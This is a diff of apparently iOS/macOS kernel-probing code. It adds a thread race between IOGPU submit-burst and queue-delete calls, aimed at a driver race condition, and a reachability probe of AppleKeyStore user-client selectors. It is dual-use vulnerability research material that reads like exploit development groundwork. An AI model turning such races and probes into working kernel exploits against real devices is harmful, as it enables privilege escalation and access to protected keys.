@@ -2395,7 +2395,8 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                 {
                     int srClsOk = 0, srClsInv = 0, srClsErr = 0;
                     int srDelOk = 0, srDelInv = 0, srDelErr = 0, srDelBurstOk = 0, srDelBurstMax = 0, srDelBurstInv = 0, srDelBurstErr = 0, srDel7ErrCnt = 0;
-                    kern_return_t srFirstClsErr = KERN_SUCCESS, srFirstDelErr = KERN_SUCCESS, srPostDelKr = KERN_SUCCESS, srDel7FirstErr = KERN_SUCCESS;
+                    int cqOnlyOk = 0, cqOnlyBurst = 0, cqOnlyErr = 0;
+                    kern_return_t srFirstClsErr = KERN_SUCCESS, srFirstDelErr = KERN_SUCCESS, srPostDelKr = KERN_SUCCESS, srDel7FirstErr = KERN_SUCCESS, srDelBurstFirstErr = KERN_SUCCESS, cqOnlyFirstErr = KERN_SUCCESS;
                     dispatch_queue_t sQ = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
                     dispatch_group_t sGrp = dispatch_group_create();
                     for (int sri = 0; sri < 24; sri++) {
@@ -2447,7 +2448,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 memcpy(sCbIn + 16, &kSz, 4);
                                 kern_return_t sRetKr = mach_port_mod_refs(mach_task_self(), sConn, MACH_PORT_RIGHT_SEND, 1);
                                 __block atomic_int sGate = 0;
-                                __block kern_return_t thSubKr = KERN_FAILURE;
+                                __block kern_return_t thSubKr = KERN_FAILURE, thBurstFirstErr = KERN_SUCCESS;
                                 __block int thBurstOk = 0, thBurstInv = 0, thBurstErr = 0;
                                 dispatch_group_async(sGrp, sQ, ^{
                                     uint64_t sSc25[4] = { (uint64_t)sCqId, 0, 1, (uint64_t)subHitSz };
@@ -2464,7 +2465,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                         if (qbi == 0) thSubKr = bkr;
                                         if (bkr == KERN_SUCCESS) thBurstOk++;
                                         else if (bkr == (kern_return_t)0x10000003 || bkr == (kern_return_t)0x10000004 || bkr == (kern_return_t)0xe00002c0) thBurstInv++;
-                                        else thBurstErr++;
+                                        else { if (thBurstErr == 0) thBurstFirstErr = bkr; thBurstErr++; }
                                     }
                                 });
                                 while (atomic_load_explicit(&sGate, memory_order_acquire) < 1) {
@@ -2496,6 +2497,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                     srDelBurstOk += thBurstOk;
                                     if (thBurstOk > srDelBurstMax) srDelBurstMax = thBurstOk;
                                     srDelBurstInv += thBurstInv;
+                                    if (thBurstErr > 0 && srDelBurstErr == 0) srDelBurstFirstErr = thBurstFirstErr;
                                     srDelBurstErr += thBurstErr;
                                     if (del7Kr != KERN_SUCCESS) { if (srDel7ErrCnt == 0) srDel7FirstErr = del7Kr; srDel7ErrCnt++; }
                                     if (thSubKr == KERN_SUCCESS) srDelOk++;
@@ -2524,8 +2526,80 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                             KPDeallocateIfSameObj((vm_address_t)sNqOut[0], 0x8000, snqo);
                         }
                     }
-                    [report appendFormat:@"  IOGPU sched_race: [cls=(ok=%d,inv=%d,err=%d:0x%x), del=(ok=%d,burst=%d,maxB=%d,bInv=%d,bErr=%d,inv=%d,err=%d:0x%x,d7=%d:0x%x,post=0x%x)]\n",
-                     srClsOk, srClsInv, srClsErr, srFirstClsErr, srDelOk, srDelBurstOk, srDelBurstMax, srDelBurstInv, srDelBurstErr, srDelInv, srDelErr, srFirstDelErr, srDel7ErrCnt, srDel7FirstErr, srPostDelKr];
+                    // Also race sel=25 burst against sel=7 (delete queue) on open sConn without IOServiceClose
+                    for (int cqi = 0; cqi < 8; cqi++) {
+                        kp_io_connect_t qConn = 0;
+                        if (io->serviceOpen(gpuSvc, mach_task_self(), 1, &qConn) != KERN_SUCCESS || !qConn) continue;
+                        uint8_t *qCqIn = (uint8_t *)calloc(1, cqHitSz);
+                        uint8_t qCqOut[16] = {0}; size_t qCqOutSz = sizeof(qCqOut); uint32_t qCqId = 0;
+                        if (qCqIn && io->callMethod(qConn, 6, NULL, 0, qCqIn, cqHitSz, NULL, NULL, qCqOut, &qCqOutSz) == KERN_SUCCESS) {
+                            memcpy(&qCqId, qCqOut, 4);
+                        }
+                        if (qCqIn) free(qCqIn);
+                        uint64_t qNqArgs[2] = { 0x1000ULL, 1ULL }; uint64_t qNqOut[2] = {0}; size_t qNqSz = sizeof(qNqOut);
+                        kern_return_t qNqKr = io->callMethod(qConn, 14, qNqArgs, 2, NULL, 0, NULL, NULL, qNqOut, &qNqSz);
+                        uint32_t qNqId = (qNqKr == KERN_SUCCESS) ? (uint32_t)(qNqOut[1] & 0xffffffffULL) : 0;
+                        if (qCqId && qNqId) {
+                            uint64_t qSnq[2] = { (uint64_t)qCqId, (uint64_t)qNqId };
+                            io->callMethod(qConn, 24, qSnq, 2, NULL, 0, NULL, NULL, NULL, NULL);
+                        }
+                        uint64_t qSArgs[2] = { 0x4000, 0 }; uint64_t qCmd[2] = {0}, qSeg[2] = {0}; size_t qCmdSz = sizeof(qCmd), qSegSz = sizeof(qSeg);
+                        kern_return_t qC1 = io->callMethod(qConn, 12, qSArgs, 2, NULL, 0, NULL, NULL, qCmd, &qCmdSz);
+                        kern_return_t qC2 = io->callMethod(qConn, 12, qSArgs, 2, NULL, 0, NULL, NULL, qSeg, &qSegSz);
+                        if (qCqId && qC1 == KERN_SUCCESS && qC2 == KERN_SUCCESS && qCmd[0] && qSeg[0]) {
+                            uint8_t *qBase = (uint8_t *)(uintptr_t)qCmd[0];
+                            memset(qBase, 0, 0x1000);
+                            uint32_t kId = 2U, kSz = 0x10U; uint64_t kMs = 2ULL;
+                            memcpy(qBase + 0, &kId, 4); memcpy(qBase + 4, &kSz, 4); memcpy(qBase + 8, &kMs, 8);
+                            uint32_t *qSegP = (uint32_t *)(uintptr_t)qSeg[0];
+                            memset(qSegP, 0, 0x200); qSegP[0] = 1; qSegP[2] = 1U; qSegP[3] = 0xC0000001U; qSegP[4] = 0U; qSegP[5] = kSz;
+                            uint8_t *qCbIn = (uint8_t *)calloc(1, subHitSz);
+                            if (qCbIn) {
+                                uint32_t qCmdId = (uint32_t)(qCmd[1] >> 32), qSegId = (uint32_t)(qSeg[1] >> 32);
+                                memcpy(qCbIn + 0, &qCmdId, 4); memcpy(qCbIn + 4, &qSegId, 4); memcpy(qCbIn + 16, &kSz, 4);
+                                __block atomic_int qGate = 0;
+                                __block int qOk = 0, qErr = 0;
+                                __block kern_return_t qFirstE = KERN_SUCCESS, q0Kr = KERN_FAILURE;
+                                dispatch_group_async(sGrp, sQ, ^{
+                                    uint64_t sc25[4] = { (uint64_t)qCqId, 0, 1, (uint64_t)subHitSz };
+                                    uint32_t oc25 = 1; uint64_t out25 = 0;
+                                    atomic_store_explicit(&qGate, 1, memory_order_release);
+                                    while (atomic_load_explicit(&qGate, memory_order_acquire) < 2) {}
+                                    for (int bi = 0; bi < 8; bi++) {
+                                        kern_return_t bkr = io->callMethod(qConn, 25, sc25, 4, qCbIn, subHitSz, &out25, &oc25, NULL, NULL);
+                                        if (bi == 0) q0Kr = bkr;
+                                        if (bkr == KERN_SUCCESS) qOk++;
+                                        else { if (qErr == 0) qFirstE = bkr; qErr++; }
+                                    }
+                                });
+                                while (atomic_load_explicit(&qGate, memory_order_acquire) < 1) {}
+                                atomic_store_explicit(&qGate, 2, memory_order_release);
+                                usleep((useconds_t)(cqi & 3));
+                                uint64_t dq = (uint64_t)qCqId;
+                                io->callMethod(qConn, 7, &dq, 1, NULL, 0, NULL, NULL, NULL, NULL);
+                                dispatch_group_wait(sGrp, DISPATCH_TIME_FOREVER);
+                                if (q0Kr == KERN_SUCCESS) cqOnlyOk++;
+                                cqOnlyBurst += qOk;
+                                if (qErr > 0 && cqOnlyErr == 0) cqOnlyFirstErr = qFirstE;
+                                cqOnlyErr += qErr;
+                                free(qCbIn);
+                            }
+                        }
+                        io->serviceClose(qConn);
+                        uint32_t qo1 = 0, qo2 = 0;
+                        KPQueryRegionTopObjID((vm_address_t)qCmd[0], &qo1, NULL);
+                        KPQueryRegionTopObjID((vm_address_t)qSeg[0], &qo2, NULL);
+                        KPDeallocateIfSameObj((vm_address_t)qCmd[0], 0x4000, qo1);
+                        KPDeallocateIfSameObj((vm_address_t)qSeg[0], 0x4000, qo2);
+                        if (qNqKr == KERN_SUCCESS && qNqOut[0]) {
+                            uint32_t qnqo = 0;
+                            KPQueryRegionTopObjID((vm_address_t)qNqOut[0], &qnqo, NULL);
+                            KPDeallocateIfSameObj((vm_address_t)qNqOut[0], 0x8000, qnqo);
+                        }
+                    }
+                    [report appendFormat:@"  IOGPU sched_race: [cls=(ok=%d,inv=%d,err=%d:0x%x), del=(ok=%d,burst=%d,maxB=%d,bInv=%d,bErr=%d:0x%x,inv=%d,err=%d:0x%x,d7=%d:0x%x,post=0x%x), cqDel=(ok=%d,burst=%d,err=%d:0x%x)]\n",
+                     srClsOk, srClsInv, srClsErr, srFirstClsErr, srDelOk, srDelBurstOk, srDelBurstMax, srDelBurstInv, srDelBurstErr, srDelBurstFirstErr, srDelInv, srDelErr, srFirstDelErr, srDel7ErrCnt, srDel7FirstErr, srPostDelKr,
+                     cqOnlyOk, cqOnlyBurst, cqOnlyErr, cqOnlyFirstErr];
                 }
             }
         }
@@ -3916,6 +3990,29 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
         }
         if (srS3) io->objectRelease(srS3);
         [report appendFormat:@"  IOConnectAddClient(matrix): [%@]\n", [acOut componentsJoinedByString:@", "]];
+    }
+
+    // 4C) AppleKeyStore container reachability & selector gate check (27.0.1)
+    {
+        CFMutableDictionaryRef aksMatch = io->matching("AppleKeyStore");
+        kp_io_service_t aksSvc = aksMatch ? io->getMatchingService(0, aksMatch) : 0;
+        kp_io_connect_t aksConn = 0;
+        kern_return_t aksOpen = aksSvc ? io->serviceOpen(aksSvc, mach_task_self(), 0, &aksConn) : (kern_return_t)0xe00002f0;
+        kern_return_t aksSel0 = (kern_return_t)0xe00002bd, aksSel2 = (kern_return_t)0xe00002bd, aksSel10 = (kern_return_t)0xe00002bd, aksSel147 = (kern_return_t)0xe00002bd;
+        if (aksOpen == KERN_SUCCESS && aksConn) {
+            uint64_t aksOut = 0; uint32_t aksOutCnt = 1;
+            aksSel0 = io->callMethod(aksConn, 0, NULL, 0, NULL, 0, &aksOut, &aksOutCnt, NULL, NULL);
+            uint64_t s2In[6] = {0}; uint64_t s2Out = 0; uint32_t s2OutCnt = 1;
+            aksSel2 = io->callMethod(aksConn, 2, s2In, 6, NULL, 0, &s2Out, &s2OutCnt, NULL, NULL);
+            uint8_t s10Out[64] = {0}; size_t s10OutSz = sizeof(s10Out);
+            aksSel10 = io->callMethod(aksConn, 10, NULL, 0, NULL, 0, NULL, NULL, s10Out, &s10OutSz);
+            uint64_t s147Out = 0; uint32_t s147OutCnt = 1;
+            aksSel147 = io->callMethod(aksConn, 147, NULL, 0, NULL, 0, &s147Out, &s147OutCnt, NULL, NULL);
+            io->serviceClose(aksConn);
+        }
+        if (aksSvc) io->objectRelease(aksSvc);
+        [report appendFormat:@"  AppleKeyStore t=0: open=0x%x sel0=0x%x sel2=0x%x sel10=0x%x sel147=0x%x\n",
+         aksOpen, aksSel0, aksSel2, aksSel10, aksSel147];
     }
 
     if (liveSurf) CFRelease(liveSurf);
